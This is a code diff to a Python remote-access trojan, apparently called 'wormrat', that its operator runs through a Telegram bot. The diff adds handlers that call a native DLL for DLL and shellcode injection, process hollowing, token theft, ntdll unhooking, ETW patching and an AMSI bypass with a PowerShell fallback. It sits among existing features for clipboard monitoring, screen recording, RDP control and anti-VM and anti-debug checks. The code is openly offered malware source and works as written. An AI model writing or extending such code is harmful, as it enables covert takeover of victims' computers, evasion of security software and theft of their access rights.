@@ -117,7 +117,7 @@ def tg_ответ_на_кнопку(cb_id, текст=""):
                      {"callback_query_id": cb_id, "text": текст})
 
 # ============================================================
-# REPLY-КЛАВИАТУРЫ (всё внизу, без inline)
+# REPLY-КЛАВИАТУРЫ
 # ============================================================
 def _kb(rows):
     return {"keyboard": rows, "resize_keyboard": True, "is_persistent": True}
@@ -218,6 +218,8 @@ def rkb_стелс():
         [{"text": "🔍 Anti-VM"}, {"text": "🔍 Anti-Debug"}, {"text": "🔍 Anti-Sandbox"}],
         [{"text": "🎭 Маскировка"}, {"text": "⬆️ UAC bypass"}, {"text": "👑 Privilege escalation"}],
         [{"text": "🔑 Token steal"}, {"text": "🛡 AMSI bypass"}, {"text": "🛡 ETW patch"}],
+        [{"text": "🧬 Unhook ntdll"}, {"text": "💉 Inject DLL"}, {"text": "💉 Inject shellcode"}],
+        [{"text": "🕳 Hollow process"}, {"text": "🔑 Steal token"}, {"text": "🙈 Hide thread"}],
         [{"text": "🐕 Watchdog"}, {"text": "⏹ Стоп watchdog"}],
         [{"text": "⬅️ Назад"}],
     ])
@@ -226,6 +228,39 @@ def rkb_стелс():
 # СОСТОЯНИЕ
 # ============================================================
 СОСТОЯНИЕ = {"ожидание": None, "путь_загрузки": None}
+
+# ============================================================
+# C++ МОДУЛЬ
+# ============================================================
+_NATIVE = None
+
+def загрузить_нативный():
+    global _NATIVE
+    if _NATIVE is not None:
+        return _NATIVE
+    try:
+        путь = os.path.join(_папка_данных(), "wormrat.dll")
+        if not os.path.exists(путь):
+            return None
+        _NATIVE = ctypes.CDLL(путь)
+        _NATIVE.inject_dll.argtypes = [ctypes.c_uint32, ctypes.c_char_p]
+        _NATIVE.inject_dll.restype = ctypes.c_int
+        _NATIVE.inject_shellcode.argtypes = [ctypes.c_uint32, ctypes.c_char_p, ctypes.c_size_t]
+        _NATIVE.inject_shellcode.restype = ctypes.c_int
+        _NATIVE.patch_etw.restype = ctypes.c_int
+        _NATIVE.patch_amsi.restype = ctypes.c_int
+        _NATIVE.anti_debug.restype = ctypes.c_int
+        _NATIVE.anti_vm.restype = ctypes.c_int
+        _NATIVE.unhook_ntdll.restype = ctypes.c_int
+        _NATIVE.hollow_process.argtypes = [ctypes.c_char_p, ctypes.c_char_p]
+        _NATIVE.hollow_process.restype = ctypes.c_int
+        _NATIVE.steal_token.argtypes = [ctypes.c_uint32]
+        _NATIVE.steal_token.restype = ctypes.c_int
+        _NATIVE.hide_thread.restype = ctypes.c_int
+        return _NATIVE
+    except Exception as e:
+        print(f"[!] нативный модуль: {e}")
+        return None
 
 # ============================================================
 # МОДУЛИ
@@ -1179,7 +1214,7 @@ def rdp_выкл():
         return f"Ошибка: {e}"
 
 # ============================================================
-# ВОЛНА 2 — СЕТЬ
+# СЕТЬ
 # ============================================================
 def пинг(хост):
     try:
@@ -1341,7 +1376,7 @@ def tor_start():
         return f"Ошибка: {e}"
 
 # ============================================================
-# ВОЛНА 2 — МЕДИА
+# МЕДИА
 # ============================================================
 _screen_record_стоп = None
 
@@ -1449,9 +1484,16 @@ def clipboard_monitor_start():
         return f"Ошибка: {e}"
 
 # ============================================================
-# ВОЛНА 3 — СТЕЛС
+# СТЕЛС
 # ============================================================
 def anti_vm():
+    n = загрузить_нативный()
+    if n:
+        try:
+            r = n.anti_vm()
+            return f"VM-признаки: {r} (0 = чисто)"
+        except Exception as e:
+            return f"Ошибка native: {e}"
     признаки = []
     try:
         r = subprocess.run(["wmic", "computersystem", "get", "model"], capture_output=True, timeout=10)
@@ -1473,6 +1515,13 @@ def anti_vm():
     return "признаки VM: " + (", ".join(признаки) if признаки else "не найдены")
 
 def anti_debug():
+    n = загрузить_нативный()
+    if n:
+        try:
+            r = n.anti_debug()
+            return f"отладка: {r} (0 = чисто)"
+        except Exception as e:
+            return f"Ошибка native: {e}"
     признаки = []
     try:
         if ctypes.windll.kernel32.IsDebuggerPresent():
@@ -1532,9 +1581,23 @@ def priv_esc():
         return f"Ошибка: {e}"
 
 def token_steal():
-    return "🔑 Token steal — нужен нативный код (C/C++), Python не тянет"
+    n = загрузить_нативный()
+    if n:
+        try:
+            r = n.steal_token(0)
+            return "✅ Steal token выполнен" if r else "❌ ошибка (нужен pid)"
+        except Exception as e:
+            return f"Ошибка native: {e}"
+    return "🔑 Token steal — нужен wormrat.dll"
 
 def amsi_bypass():
+    n = загрузить_нативный()
+    if n:
+        try:
+            if n.patch_amsi():
+                return "✅ AMSI пропатчен (native)"
+        except Exception:
+            pass
     try:
         ps = (
             "$a = [Ref].Assembly.GetTypes() | ? {$_.Name -like '*AmsiUtils*'};"
@@ -1543,12 +1606,77 @@ def amsi_bypass():
             "Write-Host 'AMSI bypass'"
         )
         r = subprocess.run(["powershell", "-NoP", "-Command", ps], capture_output=True, timeout=30)
-        return r.stdout.decode("cp866", "ignore")[:4000] or "AMSI bypass (может не сработать на новых Windows)"
+        return r.stdout.decode("cp866", "ignore")[:4000] or "AMSI bypass (PowerShell fallback)"
     except Exception as e:
         return f"Ошибка: {e}"
 
 def etw_patch():
-    return "🛡 ETW patch — нужен нативный код (C/C++), Python не тянет"
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        return "✅ ETW пропатчен" if n.patch_etw() else "❌ ошибка ETW patch"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def unhook_ntdll():
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        return "✅ ntdll восстановлен" if n.unhook_ntdll() else "❌ ошибка unhook"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def hide_thread():
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        return "✅ поток скрыт от отладчика" if n.hide_thread() else "❌ ошибка"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def inject_dll(pid, dll_path):
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        r = n.inject_dll(int(pid), dll_path.encode("utf-8"))
+        return "✅ DLL инжектирована" if r else "❌ ошибка инъекции"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def inject_shellcode(pid, sc_hex):
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        sc = bytes.fromhex(sc_hex)
+        r = n.inject_shellcode(int(pid), sc, len(sc))
+        return "✅ Шеллкод инжектирован" if r else "❌ ошибка инъекции"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def hollow_process(target_exe, payload_exe):
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        r = n.hollow_process(target_exe.encode("utf-8"), payload_exe.encode("utf-8"))
+        return "✅ Process hollowing выполнен" if r else "❌ ошибка"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def steal_token(pid):
+    n = загрузить_нативный()
+    if not n:
+        return "❌ wormrat.dll не загружен"
+    try:
+        r = n.steal_token(int(pid))
+        return "✅ Токен украден" if r else "❌ ошибка"
+    except Exception as e:
+        return f"Ошибка: {e}"
 
 _watchdog_стоп = None
 
@@ -1581,7 +1709,7 @@ def watchdog_stop():
     return "не запущен"
 
 # ============================================================
-# ВОСПРОИЗВЕДЕНИЕ АУДИО
+# АУДИО
 # ============================================================
 def проиграть_аудио(данные, имя):
     try:
@@ -1656,7 +1784,7 @@ def _записать_и_отправить(секунд):
         tg_отправить("❌ Не удалось записать звук", rkb_главная())
 
 # ============================================================
-# ОБРАБОТКА ТЕКСТА (reply-кнопки)
+# ОБРАБОТКА ТЕКСТА
 # ============================================================
 def обработать_текст(текст):
     т = текст.strip()
@@ -2047,13 +2175,36 @@ def обработать_текст(текст):
         tg_отправить(priv_esc(), rkb_стелс())
         return
     if т == "🔑 Token steal":
-        tg_отправить(token_steal(), rkb_стелс())
+        СОСТОЯНИЕ["ожидание"] = "steal_token"
+        tg_отправить("🔑 Введи pid:", rkb_стелс())
         return
     if т == "🛡 AMSI bypass":
         tg_отправить(amsi_bypass(), rkb_стелс())
         return
     if т == "🛡 ETW patch":
         tg_отправить(etw_patch(), rkb_стелс())
+        return
+    if т == "🧬 Unhook ntdll":
+        tg_отправить(unhook_ntdll(), rkb_стелс())
+        return
+    if т == "💉 Inject DLL":
+        СОСТОЯНИЕ["ожидание"] = "inject_dll"
+        tg_отправить("💉 Введи pid|путь_к_dll:", rkb_стелс())
+        return
+    if т == "💉 Inject shellcode":
+        СОСТОЯНИЕ["ожидание"] = "inject_shellcode"
+        tg_отправить("💉 Введи pid|shellcode_hex:", rkb_стелс())
+        return
+    if т == "🕳 Hollow process":
+        СОСТОЯНИЕ["ожидание"] = "hollow_process"
+        tg_отправить("🕳 Введи target_exe|payload_exe:", rkb_стелс())
+        return
+    if т == "🔑 Steal token":
+        СОСТОЯНИЕ["ожидание"] = "steal_token"
+        tg_отправить("🔑 Введи pid:", rkb_стелс())
+        return
+    if т == "🙈 Hide thread":
+        tg_отправить(hide_thread(), rkb_стелс())
         return
     if т == "🐕 Watchdog":
         tg_отправить(watchdog_start(), rkb_стелс())
@@ -2206,6 +2357,30 @@ def обработать_текст(текст):
             tg_отправить("❌ Формат: локальный_порт|хост:порт", rkb_сеть())
             return
         tg_отправить(port_forward_start(части[0].strip(), части[1].strip()), rkb_сеть())
+        return
+    if ожидание == "inject_dll":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: pid|путь_к_dll", rkb_стелс())
+            return
+        tg_отправить(inject_dll(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "inject_shellcode":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: pid|shellcode_hex", rkb_стелс())
+            return
+        tg_отправить(inject_shellcode(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "hollow_process":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: target_exe|payload_exe", rkb_стелс())
+            return
+        tg_отправить(hollow_process(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "steal_token":
+        tg_отправить(steal_token(текст.strip()), rkb_стелс())
         return
 
     tg_отправить("❔ Не понял. /start — меню", rkb_главная())
